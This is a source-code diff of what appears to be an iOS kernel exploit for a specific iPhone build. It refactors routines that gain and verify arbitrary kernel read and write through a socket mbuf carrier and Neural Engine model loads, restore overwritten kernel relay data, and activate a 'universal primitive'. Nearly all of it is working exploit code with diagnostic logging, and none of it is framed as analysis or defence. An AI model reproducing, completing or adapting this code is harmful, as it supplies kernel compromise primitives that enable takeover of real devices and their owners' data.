+    // The metadata restores have time to land while later restores are
+    // issued, but +0x48/+0x90 are last and need their own completion
+    // window before comparing the frozen snapshot.
+    if (needsAsyncReadSettle) {
+        usleep(900 * 1000);
+        [self emit:[NSString stringWithFormat:
+            @"KREAD RESTORE_SETTLE profile=%s post_restore_ms=900",
+            _profile->identifier]];
+    }
+    relayRestored = HostVMInfo64Copy(1, &hostReturn, &hostCount);
+    restoreVerified = restoreIssued && relayRestored &&
+        RelayBytesEqual(relayBefore, relayRestored,
+                        _profile->hostVMInfo64Size);
+    // A completed read can republish owned lanes after the first restore
+    // batch. Compare the snapshot, reapply only differing qwords, and
+    // bound the retry count.
+    if (needsAsyncReadSettle && restoreIssued && relayRestored &&
+        !restoreVerified) {
+        for (NSUInteger attempt = 1;
+             attempt <= 2 && restoreIssued && !restoreVerified;
+             ++attempt) {
+            NSUInteger retryCount = 0;
             for (NSUInteger i = 0;
-                 i < sizeof(restoreOffsets) / sizeof(restoreOffsets[0]); ++i) {
+                 i < sizeof(restoreOffsets) / sizeof(restoreOffsets[0]);
+                 ++i) {
                 NSUInteger offset = restoreOffsets[i];
-                if (Read64(relayRestored, offset) !=
-                    Read64(relayAfter, offset)) {
-                    restoreVerified = YES;
+                if (Read64(relayRestored, offset) ==
+                    Read64(relayBefore, offset)) continue;
+                ++retryCount;
+                NSError *oneError = nil;
+                BOOL oneRestored = [self bootstrapWrite64AtAddress:
+                    relay + offset value:Read64(relayBefore, offset)
+                    error:&oneError];
+                if (!oneRestored) {
+                    restoreIssued = NO;
+                    if (!firstRestoreError) firstRestoreError = oneError;
                     break;
                 }
-            }
-        }
-    } else {
-        // H18 completes the read program asynchronously after loadModelData
-        // returns. H12 also showed late +0xa0/+0xa8/+0xc0 stores after its
-        // first composed restore batch. Waiting before any restore prevents
-        // that cleanup from republishing owned relay bytes.
-        if (needsAsyncReadSettle) {
-            usleep(900 * 1000);
-            [self emit:[NSString stringWithFormat:
-                @"KREAD RESTORE_SETTLE profile=%s pre_restore_ms=900",
-                _profile->identifier]];
-        }
-        for (NSUInteger i = 0;
-             i < sizeof(restoreOffsets) / sizeof(restoreOffsets[0]); ++i) {
-            NSUInteger offset = restoreOffsets[i];
-            NSError *oneError = nil;
-            // Profiles without a safe direct-exact graph restore the owned
-            // relay through the bounded bootstrap carrier. H18 alone needs
-            // the batch visibility settle below.
-            BOOL composedExact = UsesComposedExactWrite(_profile);
-            BOOL oneRestored =
-                (_bootstrapRestoreOnly || composedExact || profileReadOnly) ?
-                [self bootstrapWrite64AtAddress:relay + offset
-                                          value:Read64(relayBefore, offset)
-                                          error:&oneError] :
-                [self write64ExactAtAddress:relay + offset
-                                      value:Read64(relayBefore, offset)
-                                      error:&oneError];
-            if (!oneRestored) {
-                restoreIssued = NO;
-                if (!firstRestoreError) firstRestoreError = oneError;
-            }
-            [self emit:[NSString stringWithFormat:
-                @"KREAD RESTORE current=%lu total=6 pointer=%@ elapsed_ms=%llu",
-                (unsigned long)(i + 1), Hex64(relay + offset),
-                ElapsedMilliseconds(restoreStart)]];
-        }
-        // A composed restore can return before its final stores are visible.
-        // The metadata restores have time to land while later restores are
-        // issued, but +0x48/+0x90 are last and need their own completion
-        // window before comparing the frozen snapshot.
-        if (needsAsyncReadSettle) {
-            usleep(900 * 1000);
-            [self emit:[NSString stringWithFormat:
-                @"KREAD RESTORE_SETTLE profile=%s post_restore_ms=900",
-                _profile->identifier]];
-        }
-        relayRestored = HostVMInfo64Copy(1, &hostReturn, &hostCount);
-        restoreVerified = restoreIssued && relayRestored &&
-            RelayBytesEqual(relayBefore, relayRestored,
-                            _profile->hostVMInfo64Size);
-        // A completed read can republish owned lanes after the first restore
-        // batch. Compare the snapshot, reapply only differing qwords, and
-        // bound the retry count.
-        if (needsAsyncReadSettle && restoreIssued && relayRestored &&
-            !restoreVerified) {
-            for (NSUInteger attempt = 1;
-                 attempt <= 2 && restoreIssued && !restoreVerified;
-                 ++attempt) {
-                NSUInteger retryCount = 0;
-                for (NSUInteger i = 0;
-                     i < sizeof(restoreOffsets) / sizeof(restoreOffsets[0]);
-                     ++i) {
-                    NSUInteger offset = restoreOffsets[i];
-                    if (Read64(relayRestored, offset) ==
-                        Read64(relayBefore, offset)) continue;
-                    ++retryCount;
-                    NSError *oneError = nil;
-                    BOOL oneRestored = [self bootstrapWrite64AtAddress:
-                        relay + offset value:Read64(relayBefore, offset)
-                        error:&oneError];
-                    if (!oneRestored) {
-                        restoreIssued = NO;
-                        if (!firstRestoreError) firstRestoreError = oneError;
-                        break;
-                    }
-                    [self emit:[NSString stringWithFormat:
-                        @"KREAD RESTORE_RETRY attempt=%lu pointer=%@ expected=%@",
-                        (unsigned long)attempt, Hex64(relay + offset),
-                        Hex64(Read64(relayBefore, offset))]];
-                }
-                if (!restoreIssued) break;
-                usleep(900 * 1000);
-                relayRestored = HostVMInfo64Copy(1, &hostReturn, &hostCount);
-                restoreVerified = relayRestored &&
-                    RelayBytesEqual(relayBefore, relayRestored,
-                                    _profile->hostVMInfo64Size);
                 [self emit:[NSString stringWithFormat:
-                    @"KREAD RESTORE_RETRY_RESULT attempt=%lu fields=%lu verified=%d",
-                    (unsigned long)attempt, (unsigned long)retryCount,
-                    restoreVerified]];
+                    @"KREAD RESTORE_RETRY attempt=%lu pointer=%@ expected=%@",
+                    (unsigned long)attempt, Hex64(relay + offset),
+                    Hex64(Read64(relayBefore, offset))]];
             }
-        }
-        resetCurrent = [self zero64AtAddress:control + 8
-                                        error:&resetCurrentError];
-        resetLast = [self zero64AtAddress:control error:&resetLastError];
-        if (h12NativeReadCarrier && resetCurrent && resetLast) {
-            // H12's successful native zero program can finish publishing
-            // parser bookkeeping after loadModelData returns. Do not sample
-            // the rearmed cache in that completion window.
+            if (!restoreIssued) break;
             usleep(900 * 1000);
-            [self emit:@"KREAD REARM_SETTLE profile=iphone12,1-24B156 ms=900"];
-        }
-        NSData *relayRearmed = resetCurrent && resetLast ?
-            HostVMInfo64Copy(1, &hostReturn, &hostCount) : nil;
-        controlsRearmed = relayRearmed != nil;
-        if (h12NativeReadCarrier && relayRearmed) {
-            // The composed restore loads themselves publish fresh H11
-            // bookkeeping into +0xa0/+0xa8/+0xc0.  Those words therefore
-            // cannot equal the frozen pre-read snapshot.  Resetting the
-            // HOST_VM_INFO64 controls makes the owning subsystem rebuild the
-            // relay. Freeze that freshly rebuilt snapshot before comparing:
-            // unfrozen vm_statistics64 counters are live and need not remain
-            // byte-identical even across adjacent calls.
-            NSError *refreshFreezeError = nil;
-            BOOL refreshFreezeLast = [self write64MaxAtAddress:control
-                                                          value:UINT64_MAX
-                                                          error:&refreshFreezeError];
-            BOOL refreshFreezeCurrent = refreshFreezeLast &&
-                [self write64MaxAtAddress:control + 8 value:0x100
-                                    error:&refreshFreezeError];
-            NSData *relayRearmedCheck = refreshFreezeCurrent ?
-                HostVMInfo64Copy(1, &hostReturn, &hostCount) : nil;
-            restoreVerified = refreshFreezeCurrent && relayRearmedCheck &&
-                RelayBytesEqual(relayRearmed, relayRearmedCheck,
+            relayRestored = HostVMInfo64Copy(1, &hostReturn, &hostCount);
+            restoreVerified = relayRestored &&
+                RelayBytesEqual(relayBefore, relayRestored,
                                 _profile->hostVMInfo64Size);
-            if (relayRearmedCheck) relayRestored = relayRearmedCheck;
-
-            // Leave the shared cache in its normal, unfrozen state even when
-            // the comparison failed.
-            NSError *finalCurrentError = nil;
-            NSError *finalLastError = nil;
-            BOOL finalCurrent = [self zero64AtAddress:control + 8
-                                                error:&finalCurrentError];
-            BOOL finalLast = [self zero64AtAddress:control
-                                             error:&finalLastError];
-            if (finalCurrent && finalLast) usleep(900 * 1000);
-            resetCurrent = resetCurrent && finalCurrent;
-            resetLast = resetLast && finalLast;
-            controlsRearmed = finalCurrent && finalLast;
-            if (!finalCurrent && !resetCurrentError)
-                resetCurrentError = finalCurrentError;
-            if (!finalLast && !resetLastError)
-                resetLastError = finalLastError;
             [self emit:[NSString stringWithFormat:
-                @"KREAD RESTORE_REFRESH profile=%s frozen=%d verified=%d controls_rearmed=%d",
-                _profile->identifier, refreshFreezeCurrent, restoreVerified,
-                controlsRearmed]];
+                @"KREAD RESTORE_RETRY_RESULT attempt=%lu fields=%lu verified=%d",
+                (unsigned long)attempt, (unsigned long)retryCount,
+                restoreVerified]];
         }
+    }
+    resetCurrent = [self zero64AtAddress:control + 8
+                                    error:&resetCurrentError];
+    resetLast = [self zero64AtAddress:control error:&resetLastError];
+    if (h12NativeReadCarrier && resetCurrent && resetLast) {
+        // H12's successful native zero program can finish publishing
+        // parser bookkeeping after loadModelData returns. Do not sample
+        // the rearmed cache in that completion window.
+        usleep(900 * 1000);
+        [self emit:@"KREAD REARM_SETTLE profile=iphone12,1-24B156 ms=900"];
+    }
+    NSData *relayRearmed = resetCurrent && resetLast ?
+        HostVMInfo64Copy(1, &hostReturn, &hostCount) : nil;
+    controlsRearmed = relayRearmed != nil;
+    if (h12NativeReadCarrier && relayRearmed) {
+        // The composed restore loads themselves publish fresh H11
+        // bookkeeping into +0xa0/+0xa8/+0xc0.  Those words therefore
+        // cannot equal the frozen pre-read snapshot.  Resetting the
+        // HOST_VM_INFO64 controls makes the owning subsystem rebuild the
+        // relay. Freeze that freshly rebuilt snapshot before comparing:
+        // unfrozen vm_statistics64 counters are live and need not remain
+        // byte-identical even across adjacent calls.
+        NSError *refreshFreezeError = nil;
+        BOOL refreshFreezeLast = [self write64MaxAtAddress:control
+                                                      value:UINT64_MAX
+                                                      error:&refreshFreezeError];
+        BOOL refreshFreezeCurrent = refreshFreezeLast &&
+            [self write64MaxAtAddress:control + 8 value:0x100
+                                error:&refreshFreezeError];
+        NSData *relayRearmedCheck = refreshFreezeCurrent ?
+            HostVMInfo64Copy(1, &hostReturn, &hostCount) : nil;
+        restoreVerified = refreshFreezeCurrent && relayRearmedCheck &&
+            RelayBytesEqual(relayRearmed, relayRearmedCheck,
+                            _profile->hostVMInfo64Size);
+        if (relayRearmedCheck) relayRestored = relayRearmedCheck;
+
+        // Leave the shared cache in its normal, unfrozen state even when
+        // the comparison failed.
+        NSError *finalCurrentError = nil;
+        NSError *finalLastError = nil;
+        BOOL finalCurrent = [self zero64AtAddress:control + 8
+                                            error:&finalCurrentError];
+        BOOL finalLast = [self zero64AtAddress:control
+                                         error:&finalLastError];
+        if (finalCurrent && finalLast) usleep(900 * 1000);
+        resetCurrent = resetCurrent && finalCurrent;
+        resetLast = resetLast && finalLast;
+        controlsRearmed = finalCurrent && finalLast;
+        if (!finalCurrent && !resetCurrentError)
+            resetCurrentError = finalCurrentError;
+        if (!finalLast && !resetLastError)
+            resetLastError = finalLastError;
+        [self emit:[NSString stringWithFormat:
+            @"KREAD RESTORE_REFRESH profile=%s frozen=%d verified=%d controls_rearmed=%d",
+            _profile->identifier, refreshFreezeCurrent, restoreVerified,
+            controlsRearmed]];
     }
     uint64_t restoreMs = ElapsedMilliseconds(restoreStart);
     BOOL restoredSaved = relayRestored && DurableWriteData(
@@ -3802,22 +2991,18 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         @"kread64 copyout observed=%@ low=0x%08x high=0x%08x after_saved=%d restore_mode=%@ restore_issued=%d restore_verified=%d restored_saved=%d controls_rearmed=%d carrier_ms=%llu restore_ms=%llu total_ms=%llu",
         Hex64(decoded), relayAfter ? Read32(relayAfter, 0x48) : 0,
         relayAfter ? Read32(relayAfter, 0x90) : 0, afterSaved,
-        _readPrimeOnly ? @"natural-refresh" :
-            (h12NativeReadCarrier ? @"refresh-verified" : @"exact"),
+        h12NativeReadCarrier ? @"refresh-verified" : @"exact",
         restoreIssued, restoreVerified, restoredSaved, controlsRearmed,
         carrierMs, restoreMs, ElapsedMilliseconds(readStart)]];
 
     if (!restoreIssued) {
         return [self fail:[NSString stringWithFormat:
-            @"relay %@ failed: %@",
-            _readPrimeOnly ? @"natural refresh" : @"restore",
+            @"relay restore failed: %@",
             firstRestoreError.localizedDescription ?: @"unknown"]
                          code:38 error:error];
     }
     if (!restoreVerified) {
-        return [self fail:_readPrimeOnly ?
-            @"relay natural-refresh verification failed" :
-            @"relay exact-restore verification failed"
+        return [self fail:@"relay exact-restore verification failed"
                          code:39 error:error];
     }
     if (!resetCurrent || !resetLast || !controlsRearmed) {
@@ -3876,7 +3061,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         @"kread64 PASS target=%@ value=%@ low=0x%08x high=0x%08x direct_copyout=1 relay_restore_mode=%@ transport=%@ setup_ms=%llu preflight_ms=%llu carrier_ms=%llu restore_ms=%llu total_ms=%llu",
         Hex64(address), Hex64(decoded), Read32(relayAfter, 0x48),
         Read32(relayAfter, 0x90),
-        _readPrimeOnly ? @"natural-refresh" : @"exact",
+        @"exact",
         completedLoad ? @"loaded" : [NSString stringWithFormat:
             @"post-store-code%ld-underlying%u-stage%u",
             (long)result.loadError.code, underlying.unsignedIntValue,
@@ -3897,8 +3082,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                          code:84 error:error];
     }
     if (!self.ready ||
-        !(self.capabilities & KRWCapabilityArbitraryMappedRead) ||
-        !(self.capabilities & KRWCapabilityArbitraryMappedWrite)) {
+        !(self.features & KRWTargetFeatureMappedRead) ||
+        !(self.features & KRWTargetFeatureMappedWrite)) {
         return [self fail:
             @"bulk session requires initialized mapped read/write"
                          code:84 error:error];
@@ -4676,6 +3861,52 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     return YES;
 }
 
+- (BOOL)activateUniversalPrimitiveWithError:(NSError **)error {
+    if (_primitiveRoute != KRWPrimitiveRouteInactive) return YES;
+    if (!self.ready || self.staged) {
+        return [self fail:@"primitive activation requires completed initialization"
+                         code:99 error:error];
+    }
+
+    const uint64_t required = KRWTargetFeatureMappedRead |
+        KRWTargetFeatureMappedWrite;
+    if ((self.features & required) != required) {
+        return [self fail:
+            @"target does not provide complete mapped kernel read/write"
+                         code:99 error:error];
+    }
+
+    if (![self supportsStableSocketCarrier]) {
+        _primitiveRoute = KRWPrimitiveRouteModeled;
+        [self emit:@"KRW PRIMITIVE ready route=modeled read=1 write=1"];
+        return YES;
+    }
+
+    NSError *carrierError = nil;
+    if (![self openStableSocketCarrierWithError:&carrierError]) {
+        if (error) *error = carrierError;
+        return NO;
+    }
+    if (![self quiesceTransportWithTimeout:kActivationQuiesceTimeout
+                                     error:&carrierError]) {
+        NSError *closeError = nil;
+        [self closeStableSocketCarrierWithError:&closeError];
+        return [self fail:[NSString stringWithFormat:
+            @"ANE stop failed: %@; socket cleanup: %@",
+            carrierError.localizedDescription ?: @"unknown",
+            closeError.localizedDescription ?: @"complete"]
+                         code:99 error:error];
+    }
+    [self markStableSocketCarrierANEStopped];
+    if (![self isStableSocketCarrierActive]) {
+        return [self fail:@"socket primitive did not become active"
+                         code:99 error:error];
+    }
+    _primitiveRoute = KRWPrimitiveRouteSocket;
+    [self emit:@"KRW PRIMITIVE ready route=socket read=1 write=1 ane_stopped=1"];
+    return YES;
+}
+
 - (BOOL)supportsStableSocketCarrier {
     return SocketTargetForProfile(_profile) != NULL;
 }
@@ -4693,15 +3924,14 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         }
         return YES;
     }
-    return [self runSocketMbufProbeKeepingCarrier:YES error:error];
+    return [self installStableSocketCarrierWithError:error];
 }
 
 - (void)markStableSocketCarrierANEStopped {
     _socketCarrierANEStopped = _socketCarrierActive;
 }
 
-- (BOOL)runSocketMbufProbeKeepingCarrier:(BOOL)keepCarrier
-                                  error:(NSError **)error {
+- (BOOL)installStableSocketCarrierWithError:(NSError **)error {
     const KRWSocketTarget *target = SocketTargetForProfile(_profile);
     if (!self.ready || !target) {
         return [self fail:@"socket carrier requires an exact 24B156 target"
@@ -4722,7 +3952,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     const uint64_t changedMarker = UINT64_C(0x4d4255464348414e);
     void *page = MAP_FAILED;
     BOOL locked = NO, passed = NO, queueRestored = NO;
-    BOOL selfRestored = NO;
     BOOL scratchSaved = NO, scratchNeedsRestore = NO;
     BOOL scratchRestored = NO;
     int fds[2] = {-1, -1};
@@ -5138,7 +4367,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             // the first eight bytes without another ANE call.
             scratchAddress = self.reversibleScratchBase;
             if (!scratchAddress || self.reversibleScratchSize !=
-                    kKernelDataProofSpan ||
+                    kReversibleScratchSpan ||
                 !IsCanonicalKernelAddress(scratchAddress) ||
                 (scratchAddress & 7) != 0) {
                 failure = @"reversible kernel scratch cell is unavailable";
@@ -5192,29 +4421,27 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             }
             scratchNeedsRestore = NO;
             scratchRestored = YES;
-            if (keepCarrier) {
-                // Socket writes raise the receive byte count. Before the
-                // public API starts, use the carrier to return it to eight
-                // bytes so the paired sender keeps its original capacity.
-                message->data = socketAddress + 0x70;
-                message->extentData = socketAddress + 0x70;
-                message->extentSize = 8;
-                message->length = 0;
-                __sync_synchronize();
-                if (send(fds[0], &savedQueue[0], 8, MSG_DONTWAIT) != 8) {
-                    failure = @"socket carrier count normalization failed";
-                    break;
-                }
-                message->data = pageAlias + 0x300;
-                message->extentData = pageAlias + 0x300;
-                message->length = 8;
-                __sync_synchronize();
-                value = 0;
-                if (recv(fds[1], &value, 8, MSG_PEEK | MSG_DONTWAIT) != 8 ||
-                    value != originalMarker) {
-                    failure = @"socket carrier normalization read failed";
-                    break;
-                }
+            // Socket writes raise the receive byte count. Before the public
+            // API starts, return it to eight bytes so the paired sender keeps
+            // its original capacity.
+            message->data = socketAddress + 0x70;
+            message->extentData = socketAddress + 0x70;
+            message->extentSize = 8;
+            message->length = 0;
+            __sync_synchronize();
+            if (send(fds[0], &savedQueue[0], 8, MSG_DONTWAIT) != 8) {
+                failure = @"socket carrier count normalization failed";
+                break;
+            }
+            message->data = pageAlias + 0x300;
+            message->extentData = pageAlias + 0x300;
+            message->length = 8;
+            __sync_synchronize();
+            value = 0;
+            if (recv(fds[1], &value, 8, MSG_PEEK | MSG_DONTWAIT) != 8 ||
+                value != originalMarker) {
+                failure = @"socket carrier normalization read failed";
+                break;
             }
             passed = YES;
         } while (0);
@@ -5242,8 +4469,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         if (scratchNeedsRestore) {
             [self emit:@"SOCKET_MBUF_KERNEL_SCRATCH restore_failed"];
         }
-        if (keepCarrier && passed && scratchRestored &&
-            !scratchNeedsRestore) {
+        if (passed && scratchRestored && !scratchNeedsRestore) {
             _socketCarrierPage = page;
             _socketCarrierFDs[0] = fds[0];
             _socketCarrierFDs[1] = fds[1];
@@ -5275,7 +4501,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 ssize_t drained = recv(fds[1], &unused, 1, MSG_DONTWAIT);
                 queueRestored = drained == -1 &&
                     (errno == EAGAIN || errno == EWOULDBLOCK);
-                selfRestored = queueRestored;
             }
         }
         if (!queueRestored && setupWrites) {
@@ -5320,26 +4545,14 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             [self flushTranscriptDurably];
         }
     }
-    if (keepCarrier) {
-        if (!passed || !_socketCarrierActive || !scratchRestored) {
-            return [self fail:failure ?: @"stable socket carrier setup failed"
-                             code:89 error:error];
-        }
-        [self emit:[NSString stringWithFormat:
-            @"SOCKET_MBUF_CARRIER ACTIVE profile=%s socket=%@ alias=%@ reads_setup=%lu ane_setup_writes=1 kernel_read=1 kernel_write_restore=1 mutex_poisoned=0",
-            _profile->identifier, Hex64(socketAddress), Hex64(pageAlias),
-            (unsigned long)reads]];
-        return YES;
-    }
-    if (!passed || !selfRestored || !queueRestored ||
-        !scratchSaved || !scratchRestored) {
-        return [self fail:failure ?: @"socket carrier test or cleanup failed"
+    if (!passed || !_socketCarrierActive || !scratchRestored) {
+        return [self fail:failure ?: @"stable socket carrier setup failed"
                          code:89 error:error];
     }
     [self emit:[NSString stringWithFormat:
-        @"SOCKET_MBUF_KERNEL_SCRATCH PASS profile=%s pa=%@ alias=%@ scratch=%@ reads_setup=%lu ane_per_operation=0 read=1 write_restore=1 queue_restored=1 mutex_poisoned=0 fds_closed=2 retained=0",
-        _profile->identifier, Hex64(pagePhysical), Hex64(pageAlias),
-        Hex64(scratchAddress), (unsigned long)reads]];
+        @"SOCKET_MBUF_CARRIER ACTIVE profile=%s socket=%@ alias=%@ reads_setup=%lu ane_setup_writes=1 kernel_read=1 kernel_write_restore=1 mutex_poisoned=0",
+        _profile->identifier, Hex64(socketAddress), Hex64(pageAlias),
+        (unsigned long)reads]];
     return YES;
 }
 
@@ -5608,205 +4821,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     return YES;
 }
 
-- (BOOL)runBulkProbeWithError:(NSError **)error {
-    if (_bulkReadSessionActive) {
-        return [self fail:@"bulk probe requires no pre-existing session"
-                         code:88 error:error];
-    }
-    uint64_t totalStart = mach_absolute_time();
-    uint64_t phaseStart = totalStart;
-    if (![self beginBulkReadSessionWithError:error]) return NO;
-    uint64_t beginMs = ElapsedMilliseconds(phaseStart);
-
-    NSError *operationError = nil;
-    BOOL operationOK = YES;
-    const size_t windowSize = self.bulkReadWindowSize;
-    uint8_t first[16] = {0};
-    uint8_t second[16] = {0};
-    uint8_t repeated[16] = {0};
-    uint64_t firstMs = 0;
-    uint64_t nextMs = 0;
-    uint64_t repeatMs = 0;
-    uint64_t qwordMs = 0;
-    uint64_t bufferMs = 0;
-
-    phaseStart = mach_absolute_time();
-    operationOK = windowSize == sizeof(first) &&
-        [self bulkReadAtAddress:self.runtimeKernelBase output:first
-                           size:windowSize error:&operationError];
-    firstMs = ElapsedMilliseconds(phaseStart);
-    phaseStart = mach_absolute_time();
-    operationOK = operationOK &&
-        [self bulkReadAtAddress:self.runtimeKernelBase + windowSize
-                         output:second size:windowSize error:&operationError];
-    nextMs = ElapsedMilliseconds(phaseStart);
-    phaseStart = mach_absolute_time();
-    operationOK = operationOK &&
-        [self bulkReadAtAddress:self.runtimeKernelBase + windowSize
-                         output:repeated size:windowSize
-                          error:&operationError];
-    repeatMs = ElapsedMilliseconds(phaseStart);
-    uint32_t magic = 0;
-    memcpy(&magic, first, sizeof(magic));
-    operationOK = operationOK && magic == UINT32_C(0xfeedfacf) &&
-        memcmp(second, repeated, windowSize) == 0;
-    if (!operationOK && !operationError) {
-        operationError = [NSError errorWithDomain:KRWErrorDomain code:88
-            userInfo:@{NSLocalizedDescriptionKey:
-                @"bulk read proof mismatch"}];
-    }
-
-    uint64_t target = 0;
-    uint64_t targetEnd = 0;
-    uint64_t scratchEnd = 0;
-    if (__builtin_add_overflow(self.scratchAddress, kKernelDataProofOffset,
-                               &target) ||
-        __builtin_add_overflow(target, kKernelDataProofSpan, &targetEnd) ||
-        __builtin_add_overflow(self.scratchAddress, _profile->scratchSize,
-                               &scratchEnd) ||
-        targetEnd > scratchEnd) {
-        operationOK = NO;
-        operationError = [NSError errorWithDomain:KRWErrorDomain code:88
-            userInfo:@{NSLocalizedDescriptionKey:
-                @"bulk write proof scratch invariant failed"}];
-    }
-
-    uint64_t baseline = 0;
-    BOOL markerWritten = NO;
-    BOOL markerVerified = NO;
-    BOOL markerRestored = NO;
-    if (operationOK) {
-        operationOK = [self bulkReadAtAddress:target output:&baseline
-                                          size:sizeof(baseline)
-                                         error:&operationError];
-    }
-    const uint64_t marker = baseline ^ UINT64_C(0x6b72772d66617374);
-    phaseStart = mach_absolute_time();
-    if (operationOK) {
-        markerWritten = [self observedWrite64AtAddress:target value:marker
-                                                 error:&operationError];
-        uint64_t observedMarker = 0;
-        markerVerified = markerWritten &&
-            [self bulkReadAtAddress:target output:&observedMarker
-                               size:sizeof(observedMarker)
-                              error:&operationError] &&
-            observedMarker == marker;
-        NSError *restoreError = nil;
-        BOOL restoreIssued = markerWritten &&
-            [self observedWrite64AtAddress:target value:baseline
-                                     error:&restoreError];
-        uint64_t restoredValue = UINT64_MAX;
-        markerRestored = restoreIssued &&
-            [self bulkReadAtAddress:target output:&restoredValue
-                               size:sizeof(restoredValue)
-                              error:&restoreError] &&
-            restoredValue == baseline;
-        if ((!markerVerified || !markerRestored) && !operationError) {
-            operationError = restoreError ?: [NSError
-                errorWithDomain:KRWErrorDomain code:88
-                userInfo:@{NSLocalizedDescriptionKey:
-                    @"bulk qword proof verification failed"}];
-        }
-        operationOK = markerVerified && markerRestored;
-    }
-    qwordMs = ElapsedMilliseconds(phaseStart);
-
-    NSMutableData *bufferBaseline =
-        [NSMutableData dataWithLength:kKernelDataProofSpan];
-    NSMutableData *bufferExpected = nil;
-    BOOL bufferVerified = NO;
-    BOOL bufferRestored = NO;
-    phaseStart = mach_absolute_time();
-    if (operationOK) {
-        operationOK = [self bulkReadAtAddress:target
-                                       output:bufferBaseline.mutableBytes
-                                         size:bufferBaseline.length
-                                        error:&operationError];
-    }
-    if (operationOK) {
-        uint8_t payload[19] = {0};
-        const uint8_t *baselineBytes = bufferBaseline.bytes;
-        for (NSUInteger i = 0; i < sizeof(payload); ++i) {
-            payload[i] = baselineBytes[3 + i] ^ (uint8_t)(0x41U + i);
-        }
-        bufferExpected = [bufferBaseline mutableCopy];
-        memcpy((uint8_t *)bufferExpected.mutableBytes + 3, payload,
-               sizeof(payload));
-        BOOL bufferWritten = [self observedWriteBufferAtAddress:target + 3
-                                                          input:payload
-                                                           size:sizeof(payload)
-                                                          error:&operationError];
-        NSMutableData *observed =
-            [NSMutableData dataWithLength:kKernelDataProofSpan];
-        bufferVerified = bufferWritten &&
-            [self bulkReadAtAddress:target output:observed.mutableBytes
-                               size:observed.length error:&operationError] &&
-            [observed isEqualToData:bufferExpected];
-
-        NSError *restoreError = nil;
-        BOOL restoreIssued = [self observedWriteBufferAtAddress:target
-                                                           input:bufferBaseline.bytes
-                                                            size:bufferBaseline.length
-                                                           error:&restoreError];
-        NSMutableData *restored =
-            [NSMutableData dataWithLength:kKernelDataProofSpan];
-        bufferRestored = restoreIssued &&
-            [self bulkReadAtAddress:target output:restored.mutableBytes
-                               size:restored.length error:&restoreError] &&
-            [restored isEqualToData:bufferBaseline];
-        if (!bufferRestored) {
-            // Strong cleanup contract for the probe: try each baseline qword
-            // again, then prove the complete scratch span before teardown.
-            const uint64_t *baselineWords = bufferBaseline.bytes;
-            BOOL recoveryWrites = YES;
-            for (NSUInteger i = 0;
-                 i < kKernelDataProofSpan / sizeof(uint64_t); ++i) {
-                NSError *oneError = nil;
-                if (![self observedWrite64AtAddress:
-                        target + i * sizeof(uint64_t)
-                                              value:baselineWords[i]
-                                              error:&oneError]) {
-                    recoveryWrites = NO;
-                    if (!restoreError) restoreError = oneError;
-                }
-            }
-            bufferRestored = recoveryWrites &&
-                [self bulkReadAtAddress:target output:restored.mutableBytes
-                                   size:restored.length error:&restoreError] &&
-                [restored isEqualToData:bufferBaseline];
-        }
-        if ((!bufferVerified || !bufferRestored) && !operationError) {
-            operationError = restoreError ?: [NSError
-                errorWithDomain:KRWErrorDomain code:88
-                userInfo:@{NSLocalizedDescriptionKey:
-                    @"bulk buffer proof verification failed"}];
-        }
-        operationOK = bufferVerified && bufferRestored;
-    }
-    bufferMs = ElapsedMilliseconds(phaseStart);
-
-    phaseStart = mach_absolute_time();
-    NSError *endError = nil;
-    BOOL ended = [self endBulkReadSessionWithError:&endError];
-    uint64_t endMs = ElapsedMilliseconds(phaseStart);
-    if (!ended) {
-        if (error) *error = endError;
-        return NO;
-    }
-    if (!operationOK) {
-        return [self fail:[NSString stringWithFormat:
-            @"bulk probe failed after safe teardown: %@",
-            operationError.localizedDescription ?: @"verification mismatch"]
-                         code:88 error:error];
-    }
-
-    [self emit:[NSString stringWithFormat:
-        @"KBULK PROBE PASS magic=0x%08x repeated=1 qword_write=1 qword_restore=1 buffer_write=1 buffer_restore=1 begin_ms=%llu first_read_ms=%llu next_read_ms=%llu repeat_read_ms=%llu qword_ms=%llu buffer_ms=%llu end_ms=%llu total_ms=%llu",
-        magic, beginMs, firstMs, nextMs, repeatMs, qwordMs, bufferMs,
-        endMs, ElapsedMilliseconds(totalStart)]];
-    return YES;
-}
-
 - (BOOL)endBulkReadSessionWithError:(NSError **)error {
     if (!_bulkReadSessionActive) return YES;
 
@@ -6013,7 +5027,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     return YES;
 }
 
-#pragma mark - Buffer API and proof
+#pragma mark - Buffer API
 
 - (BOOL)cleanReadAtAddress:(uint64_t)address
                     output:(void *)output
@@ -6074,7 +5088,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                        size:(size_t)size
                       error:(NSError **)error {
     if (size == 0) return YES;
-    if (!(self.capabilities & KRWCapabilityArbitraryMappedWrite)) {
+    if (!(self.features & KRWTargetFeatureMappedWrite)) {
         return [self fail:
             @"clean write is unavailable without a sealed arbitrary-write carrier"
                          code:71 error:error];
@@ -6216,37 +5230,65 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         Hex64(address), size, Hex64(shadowStart), shadowLength,
         (unsigned long)wordCount, (unsigned long)changedCount,
         writeRoute,
-        (self.capabilities & KRWCapabilityTransientZeroWrite) != 0,
+        (self.features & KRWTargetFeatureTransientZeroWrite) != 0,
         ElapsedMilliseconds(cleanWriteStart)]];
     return YES;
 }
 
-- (BOOL)publicReadAtAddress:(uint64_t)address
-                     output:(void *)output
-                       size:(size_t)size
-                      error:(NSError **)error {
-    int status = krw_kreadbuf(address, output, size);
-    if (status == KRWStatusOK) return YES;
-    if (error) {
-        NSString *message = krw_last_error();
-        *error = [NSError errorWithDomain:KRWErrorDomain code:status
-            userInfo:@{NSLocalizedDescriptionKey:
-                message.length ? message : @"public kreadbuf failed"}];
+- (BOOL)readAtAddress:(uint64_t)address
+               output:(void *)output
+                 size:(size_t)size
+                error:(NSError **)error {
